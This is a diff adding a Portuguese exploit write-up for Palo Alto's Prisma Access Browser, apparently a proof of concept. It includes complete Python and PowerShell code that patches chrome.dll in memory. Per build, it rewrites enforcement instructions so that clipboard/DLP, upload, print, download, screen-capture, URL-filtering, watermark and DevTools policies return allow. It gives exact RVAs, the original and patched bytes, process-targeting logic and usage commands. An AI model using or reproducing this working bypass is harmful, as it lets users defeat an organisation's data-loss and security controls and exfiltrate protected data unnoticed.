@@ -1,3 +1,24 @@
+Exploit: PAB Multi-Policy In-Memory Patch (bypass nativo de policy)
+O que é
+Um patcher em memória que subverte o mecanismo de enforcement do Prisma Access Browser (Palo Alto). As decisões de segurança (DLP/clipboard, URL filtering, screen capture, watermark, DevTools, upload) retornadas pela extensão de policy são desserializadas e aplicadas dentro do chrome.dll do processo principal — que roda no mesmo contexto do usuário e aceita leitura/escrita de memória pelo mesmo usuário, sem verificação de integridade do código.
+
+Em vez de quebrar o fluxo inteiro, o exploit troca apenas a instrução final que carrega a decisão já parseada, transformando deny/block em allow. O binário em disco permanece intacto; a adulteração ocorre só na imagem mapeada.
+
+Mecanismo
+Descoberta do processo — localiza PrismaAccessBrowser.exe principal (exclui filhos com --type=), ranking por sessão, nº de filhos e janela ativa.
+Localização do módulo — CreateToolhelp32Snapshot acha base ASLR + caminho do chrome.dll.
+Seleção de build — o caminho escolhe o manifest de RVAs específico (151.26.5.170 ou 151.26.6.174); build desconhecido é recusado.
+Preflight — ReadProcessMemory compara bytes vivos com o original esperado; qualquer byte inesperado aborta.
+Write — VirtualProtectEx (PAGE_EXECUTE_READWRITE) → WriteProcessMemory (substituição de mesmo tamanho, footprint preservado com NOPs) → FlushInstructionCache → restaura proteção original.
+Verificação — releitura confirma igualdade byte a byte; rollback manual via restore_multi_policy_patches.ps1 (ou fechar o browser).
+Exemplo clipboard:
+
+; original — carrega enum parseada do ClipboardEventDecision
+0x18350A15E  8B842480000000   mov eax, dword [rsp+0x80]
+; patch — força enum interna allow=1, footprint preservado com NOPs
+0x18350A15E  B8010000009090   mov eax, 1 ; nop ; nop
+Código
+1. pab_pin_patch.py — primitivas de baixo nível (processo/memória)
 import argparse
 import ctypes
 import time
@@ -233,3 +254,454 @@ def main() -> None:
 
 if __name__ == "__main__":
     main()
+2. pab_multi_policy_patch.py — motor multi-policy (manifest por build)
+import argparse
+import json
+import sys
+import time
+
+from pab_pin_patch import find_chrome, kernel32, open_process, read, write
+
+
+BUILD_RVAS = {
+    "151.26.5.170": {
+        "clipboard": 0x349CA91,
+        "boolean-allow": 0x34995CA,
+        "upload": 0x3498D96,
+        "screen-capture": 0x349F580,
+        "url-filtering": 0x377B19A,
+        "navigation-capture": 0x377A470,
+        "navigation-capture-rdp": 0x377A4BC,
+        "navigation-watermark": 0x377A5F9,
+        "nav-devtools-block-off": 0x377A6F0,
+    },
+    "151.26.6.174": {
+        "clipboard": 0x350A15E,
+        "boolean-allow": 0x35064BF,
+        "upload": 0x3505BEB,
+        "screen-capture": 0x350D510,
+        "url-filtering": 0x37E78EA,
+        "navigation-capture": 0x37E6B74,
+        "navigation-capture-rdp": 0x37E6BC0,
+        "navigation-watermark": 0x37E6D49,
+        "nav-devtools-block-off": 0x37E6DF4,
+    },
+}
+
+# Native patchpoints recovered from chrome.dll for the supported PAB build.
+# Each replacement preserves the original instruction footprint.
+PATCHES = {
+    "clipboard": {
+        "rva": 0x349CA91,
+        "original": bytes.fromhex("8B842480000000"),
+        "patched": bytes.fromhex("B8010000009090"),
+        "scope": ["copy", "paste", "drag", "drop"],
+        "note": "Shared ClipboardDecision sink; force internal allow=1.",
+    },
+    "boolean-allow": {
+        "rva": 0x34995CA,
+        "original": bytes.fromhex("8A00"),
+        "patched": bytes.fromhex("B001"),
+        "scope": ["print", "print-content", "before-download", "decrypt"],
+        "note": "Shared {allow: bool} response parser; force allow=true.",
+    },
+    "upload": {
+        "rva": 0x3498D96,
+        "original": bytes.fromhex("8A842480000000"),
+        "patched": bytes.fromhex("B0019090909090"),
+        "scope": ["upload"],
+        "note": "UploadResponse sink; force allow=true and preserve remaining response fields.",
+    },
+    "screen-capture": {
+        "rva": 0x349F580,
+        "original": bytes.fromhex("8A4424380FB74C2439"),
+        "patched": bytes.fromhex("B00131C99090909090"),
+        "scope": ["screen-capture", "tab-capture"],
+        "note": "Force allow=true and clear optional secureOnly representation.",
+    },
+    "url-filtering": {
+        "rva": 0x377B19A,
+        "original": bytes.fromhex("C70602000000"),
+        "patched": bytes.fromhex("C70601000000"),
+        "scope": ["navigation-request", "navigation-response"],
+        "note": "urlFiltering.Result parser; map DENY=2 to ALLOW=1 while preserving navigation metadata.",
+    },
+    "navigation-capture": {
+        "rva": 0x377A470,
+        "original": bytes.fromhex("0FB600"),
+        "patched": bytes.fromhex("31C090"),
+        "scope": ["navigation-params-block-screen-capture"],
+        "note": "Force blockScreenCapture value=false; following OR 0x100 preserves optional-field presence.",
+    },
+    "navigation-capture-rdp": {
+        "rva": 0x377A4BC,
+        "original": bytes.fromhex("0FB600"),
+        "patched": bytes.fromhex("31C090"),
+        "scope": ["navigation-params-block-screen-capture-on-rdp"],
+        "note": "Force blockScreenCaptureOnRdp value=false; following OR 0x100 preserves optional-field presence.",
+    },
+    "navigation-watermark": {
+        "rva": 0x377A5F9,
+        "original": bytes.fromhex("7469"),
+        "patched": bytes.fromhex("EB69"),
+        "scope": ["navigation-params-watermark-url"],
+        "note": "Skip watermarkUrl parsing before string allocation; optional field remains absent.",
+    },
+    "nav-devtools-block-off": {
+        "rva": 0x377A6F0,
+        "original": bytes.fromhex("0FB600"),
+        "patched": bytes.fromhex("31C090"),
+        "scope": ["navigation-params-blockDevtools"],
+        "note": "Force optional NavigationParams.blockDevtools=false while preserving presence.",
+    },
+}
+
+
+def state_for(current: bytes, spec: dict) -> str:
+    if current == spec["original"]:
+        return "original"
+    if current == spec["patched"]:
+        return "patched"
+    return "unexpected"
+
+
+def snapshot(
+    handle: int, base: int, selected: list[str], active_patches: dict[str, dict]
+) -> list[dict]:
+    result = []
+    for name in selected:
+        spec = active_patches[name]
+        address = base + spec["rva"]
+        current = read(handle, address, len(spec["original"]))
+        result.append(
+            {
+                "feature": name,
+                "scope": spec["scope"],
+                "rva": f"0x{spec['rva']:X}",
+                "address": f"0x{address:X}",
+                "bytes": current.hex().upper(),
+                "state": state_for(current, spec),
+                "note": spec["note"],
+            }
+        )
+    return result
+
+
+def main() -> None:
+    parser = argparse.ArgumentParser(
+        description="Prisma Access Browser multi-policy in-memory patcher"
+    )
+    parser.add_argument("mode", choices=("status", "apply", "revert"))
+    parser.add_argument("pid", type=int, help="main PrismaAccessBrowser PID")
+    parser.add_argument(
+        "--features",
+        nargs="+",
+        choices=tuple(PATCHES),
+        default=list(PATCHES),
+        help="patch subset; default: every statically validated patchpoint",
+    )
+    parser.add_argument("--wait-seconds", type=float, default=0.0)
+    parser.add_argument(
+        "--approve-no-rollback",
+        action="store_true",
+        help="required for apply; confirms partial/applied state will not be auto-restored",
+    )
+    args = parser.parse_args()
+
+    if args.mode == "apply" and not args.approve_no_rollback:
+        raise SystemExit("apply requires --approve-no-rollback")
+
+    selected = list(dict.fromkeys(args.features))
+    deadline = time.monotonic() + max(0.0, args.wait_seconds)
+    while True:
+        try:
+            base, module_path = find_chrome(args.pid)
+            break
+        except RuntimeError:
+            if time.monotonic() >= deadline:
+                raise
+            time.sleep(0.05)
+
+    active_build = next(
+        (build for build in BUILD_RVAS if build in module_path), None
+    )
+    if active_build is None:
+        raise SystemExit(f"unsupported chrome.dll build: {module_path}")
+
+    active_patches = {
+        name: {**spec, "rva": BUILD_RVAS[active_build][name]}
+        for name, spec in PATCHES.items()
+    }
+
+    handle = open_process(args.pid, args.mode != "status")
+    report = {
+        "pid": args.pid,
+        "mode": args.mode,
+        "module": module_path,
+        "module_base": f"0x{base:X}",
+        "supported_build": active_build,
+        "automatic_rollback": False,
+        "requested_features": selected,
+        "preflight": [],
+        "operations": [],
+        "final": [],
+        "success": False,
+    }
+    exit_code = 0
+    try:
+        report["preflight"] = snapshot(handle, base, selected, active_patches)
+        unexpected = [x["feature"] for x in report["preflight"] if x["state"] == "unexpected"]
+        if unexpected:
+            report["error"] = "unexpected bytes: " + ", ".join(unexpected)
+            exit_code = 2
+        elif args.mode == "status":
+            report["success"] = True
+        else:
+            target_key = "patched" if args.mode == "apply" else "original"
+            expected_state = "original" if args.mode == "apply" else "patched"
+            for name in selected:
+                spec = active_patches[name]
+                address = base + spec["rva"]
+                current = read(handle, address, len(spec["original"]))
+                state = state_for(current, spec)
+                if state == target_key:
+                    report["operations"].append(
+                        {"feature": name, "result": "already-" + target_key}
+                    )
+                    continue
+                if state != expected_state:
+                    report["operations"].append(
+                        {"feature": name, "result": "refused", "state": state}
+                    )
+                    report["error"] = f"refusing {args.mode}: {name} state={state}"
+                    exit_code = 3
+                    break
+                try:
+                    write(handle, address, spec[target_key])
+                    verified = read(handle, address, len(spec[target_key])) == spec[target_key]
+                    report["operations"].append(
+                        {"feature": name, "result": "written", "verified": verified}
+                    )
+                    if not verified:
+                        report["error"] = f"verification failed: {name}"
+                        exit_code = 4
+                        break
+                except Exception as exc:
+                    # Intentionally retain all earlier writes. No implicit rollback.
+                    report["operations"].append(
+                        {"feature": name, "result": "write-error", "error": str(exc)}
+                    )
+                    report["error"] = f"partial state retained after error: {name}"
+                    exit_code = 5
+                    break
+            report["success"] = exit_code == 0
+        report["final"] = snapshot(handle, base, selected, active_patches)
+    finally:
+        kernel32.CloseHandle(handle)
+
+    print(json.dumps(report, ensure_ascii=False, separators=(",", ":")))
+    raise SystemExit(exit_code)
+
+
+if __name__ == "__main__":
+    main()
+3. poc_multi_policy_bypass_no_rollback.ps1 — orquestração
+[CmdletBinding()]
+param(
+    [int]$BrowserPid = 0,
+
+    [ValidateSet('clipboard', 'boolean-allow', 'upload', 'screen-capture', 'url-filtering', 'navigation-capture', 'navigation-capture-rdp', 'navigation-watermark', 'nav-devtools-block-off')]
+    [string[]]$Features = @('clipboard', 'boolean-allow', 'upload', 'screen-capture', 'url-filtering', 'navigation-capture', 'navigation-capture-rdp', 'navigation-watermark', 'nav-devtools-block-off'),
+
+    [switch]$ApproveLiveSessionRisk,
+
+    [switch]$ApproveNoRollback,
+
+    [switch]$StatusOnly,
+
+    [string]$EvidenceDirectory = ''
+)
+
+$ErrorActionPreference = 'Stop'
+
+if ([string]::IsNullOrWhiteSpace($EvidenceDirectory)) {
+    $EvidenceDirectory = Join-Path $PSScriptRoot 'evidence'
+}
+
+if (-not $StatusOnly -and (-not $ApproveLiveSessionRisk -or -not $ApproveNoRollback)) {
+    throw 'Both -ApproveLiveSessionRisk and -ApproveNoRollback are required.'
+}
+
+function Resolve-PrismaMainProcess {
+    param([int]$RequestedPid)
+
+    $allPrisma = @(
+        Get-CimInstance Win32_Process -Filter "Name='PrismaAccessBrowser.exe'"
+    )
+    if ($allPrisma.Count -eq 0) {
+        throw 'No PrismaAccessBrowser.exe process found.'
+    }
+
+    if ($RequestedPid -gt 0) {
+        $requested = @($allPrisma | Where-Object { $_.ProcessId -eq $RequestedPid })
+        if ($requested.Count -ne 1) {
+            throw "Requested Prisma PID not found: $RequestedPid"
+        }
+        if ([string]$requested[0].CommandLine -match '(?:^|\s)--type=') {
+            throw "Requested PID $RequestedPid is a Chromium child process, not the main browser process."
+        }
+        $native = Get-Process -Id $RequestedPid -ErrorAction Stop
+        return [pscustomobject]@{
+            Mode = 'explicit'
+            ProcessId = [int]$requested[0].ProcessId
+            ParentProcessId = [int]$requested[0].ParentProcessId
+            SessionId = [int]$native.SessionId
+            ChildCount = @($allPrisma | Where-Object { $_.ParentProcessId -eq $RequestedPid }).Count
+            HasWindow = $native.MainWindowHandle -ne 0
+            CommandLine = [string]$requested[0].CommandLine
+        }
+    }
+
+    $currentSessionId = (Get-Process -Id $PID -ErrorAction Stop).SessionId
+    $candidates = @(
+        foreach ($entry in $allPrisma) {
+            $commandLine = [string]$entry.CommandLine
+            if ([string]::IsNullOrWhiteSpace($commandLine) -or $commandLine -match '(?:^|\s)--type=') {
+                continue
+            }
+            $native = Get-Process -Id $entry.ProcessId -ErrorAction SilentlyContinue
+            if (-not $native) {
+                continue
+            }
+            [pscustomobject]@{
+                Mode = 'automatic'
+                ProcessId = [int]$entry.ProcessId
+                ParentProcessId = [int]$entry.ParentProcessId
+                SessionId = [int]$native.SessionId
+                ChildCount = @($allPrisma | Where-Object { $_.ParentProcessId -eq $entry.ProcessId }).Count
+                HasWindow = $native.MainWindowHandle -ne 0
+                StartTime = $native.StartTime
+                CommandLine = $commandLine
+            }
+        }
+    )
+    if ($candidates.Count -eq 0) {
+        throw 'Prisma processes found, but no main browser process was identified.'
+    }
+
+    $sameSession = @($candidates | Where-Object { $_.SessionId -eq $currentSessionId })
+    if ($sameSession.Count -gt 0) {
+        $candidates = $sameSession
+    }
+
+    $selected = $candidates |
+        Sort-Object `
+            @{ Expression = 'ChildCount'; Descending = $true },
+            @{ Expression = 'HasWindow'; Descending = $true },
+            @{ Expression = 'StartTime'; Descending = $true } |
+        Select-Object -First 1
+
+    if ($selected.ChildCount -eq 0 -and $candidates.Count -gt 1) {
+        throw 'Multiple main-process candidates found without child-process evidence; use -BrowserPid explicitly.'
+    }
+    return $selected
+}
+
+$target = Resolve-PrismaMainProcess -RequestedPid $BrowserPid
+$BrowserPid = [int]$target.ProcessId
+Write-Host "Prisma main PID: $BrowserPid ($($target.Mode), children=$($target.ChildCount), session=$($target.SessionId))"
+
+$pythonCandidates = @(
+    'C:\Users\rbjes\AppData\Local\Python\pythoncore-3.14-64\python.exe',
+    'python.exe'
+)
+$python = $null
+foreach ($candidate in $pythonCandidates) {
+    if (Get-Command $candidate -ErrorAction SilentlyContinue) {
+        $python = $candidate
+        break
+    }
+}
+if (-not $python) {
+    throw 'Python runtime not found.'
+}
+
+$patcher = Join-Path $PSScriptRoot 'pab_multi_policy_patch.py'
+if (-not (Test-Path -LiteralPath $patcher)) {
+    throw "Patcher not found: $patcher"
+}
+
+New-Item -ItemType Directory -Path $EvidenceDirectory -Force | Out-Null
+$timestamp = Get-Date -Format 'yyyyMMdd-HHmmss'
+$mode = if ($StatusOnly) { 'status' } else { 'apply' }
+$evidencePath = Join-Path $EvidenceDirectory "multi-policy-$mode-no-rollback-$timestamp.json"
+
+$arguments = @(
+    $patcher,
+    $mode,
+    $BrowserPid
+)
+if (-not $StatusOnly) {
+    $arguments += '--approve-no-rollback'
+}
+$arguments += '--features'
+$arguments += $Features
+
+$previousErrorActionPreference = $ErrorActionPreference
+try {
+    # Windows PowerShell promotes native stderr to ErrorRecord. Keep it inside
+    # $raw so unsupported-build/preflight failures still produce JSON evidence.
+    $ErrorActionPreference = 'Continue'
+    $raw = & $python @arguments 2>&1 | Out-String
+    $exitCode = $LASTEXITCODE
+}
+finally {
+    $ErrorActionPreference = $previousErrorActionPreference
+}
+
+try {
+    $result = $raw.Trim() | ConvertFrom-Json
+    $result | Add-Member -NotePropertyName targetDiscovery -NotePropertyValue $target -Force
+    $result | ConvertTo-Json -Depth 10 | Set-Content -LiteralPath $evidencePath -Encoding UTF8
+}
+catch {
+    [pscustomobject]@{
+        pid = $BrowserPid
+        features = $Features
+        automaticRollback = $false
+        targetDiscovery = $target
+        exitCode = $exitCode
+        rawOutput = $raw.Trim()
+    } | ConvertTo-Json -Depth 5 | Set-Content -LiteralPath $evidencePath -Encoding UTF8
+}
+
+Write-Host "Evidence: $evidencePath"
+if ($StatusOnly) {
+    Write-Host 'Status-only mode: no process memory was modified.'
+}
+else {
+    Write-Host 'Automatic rollback: DISABLED'
+    Write-Host 'Patches remain active until explicit restore or process termination.'
+}
+
+if ($exitCode -ne 0) {
+    throw "Patcher failed with exit code $exitCode. Any earlier successful writes remain active; inspect evidence."
+}
+
+if (-not $result) {
+    throw 'Patcher returned success but its JSON result could not be parsed; inspect evidence.'
+}
+
+$result.final | Format-Table feature, state, bytes -AutoSize
+Uso
+# aplicar tudo (requer sessão ativa do PAB)
+.\poc_multi_policy_bypass_no_rollback.ps1 -ApproveLiveSessionRisk -ApproveNoRollback
+
+# subset
+.\poc_multi_policy_bypass_no_rollback.ps1 -Features clipboard,url-filtering,screen-capture -ApproveLiveSessionRisk -ApproveNoRollback
+
+# checar estado (read-only)
+.\poc_multi_policy_bypass_no_rollback.ps1 -StatusOnly
+
+# rollback manual
+.\restore_multi_policy_patches.ps1 -BrowserPid <MAIN_PID>
